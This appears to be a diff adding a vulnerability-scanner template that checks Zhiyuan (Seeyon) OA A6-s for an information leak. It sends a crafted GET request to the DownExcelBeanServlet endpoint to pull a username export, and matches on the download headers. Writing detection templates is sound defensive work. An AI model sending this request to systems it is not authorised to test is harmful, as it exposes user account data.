@@ -1,0 +1,25 @@
+id: zhiyuan-oa-info-leak
+info:
+  name: Zhiyuan Oa A6-s info Leak
+  severity: info
+  tags:
+  - zhiyuan
+  - leak
+  - disclosure
+  - seeyon
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/yyoa/DownExcelBeanServlet?contenttype=username&contentvalue=&state=1&per_id=0'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: header
+    condition: and
+    words:
+    - attachment
+    - application/x-msdownload
+  - type: status
+    status:
+    - 200
